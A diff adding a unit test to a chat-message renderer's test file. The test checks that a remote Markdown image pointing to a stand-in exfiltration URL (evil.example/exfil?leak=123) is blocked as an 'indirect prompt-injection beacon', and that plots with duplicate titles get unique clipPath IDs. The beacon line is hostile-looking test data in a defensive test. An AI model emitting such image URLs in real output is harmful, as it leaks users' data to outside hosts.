@@ -144,4 +144,35 @@ describe('RichMessageContent Markdown + KaTeX rendering', () => {
     expect(svg?.textContent).toContain('Samarkand');
     expect(svg?.querySelectorAll('path').length).toBeGreaterThanOrEqual(3);
   });
+
+  it('blocks remote Markdown images to prevent indirect prompt-injection beacons and gives duplicate-title plots unique SVG clipPath IDs', async () => {
+    const plotJson = JSON.stringify({
+      type: 'plot',
+      title: 'Same Plot Title',
+      xDomain: [-2, 2],
+      series: [{ label: 'f(x)', expression: 'x^2', style: 'line', color: 'indigo' }],
+    });
+    const content = [
+      'Check out ![secret beacon](https://evil.example/exfil?leak=123)',
+      '```epistemic-visual',
+      plotJson,
+      '```',
+      '```epistemic-visual',
+      plotJson,
+      '```',
+    ].join('\n');
+
+    await act(async () => {
+      root.render(<RichMessageContent content={content} variant="assistant" />);
+    });
+
+    expect(container.querySelector('img')).toBeNull();
+    expect(container.textContent).toContain('[External image blocked: secret beacon]');
+
+    const clipPaths = Array.from(container.querySelectorAll('clipPath'));
+    expect(clipPaths).toHaveLength(2);
+    expect(clipPaths[0]?.id).toBeTruthy();
+    expect(clipPaths[1]?.id).toBeTruthy();
+    expect(clipPaths[0]?.id).not.toBe(clipPaths[1]?.id);
+  });
 });
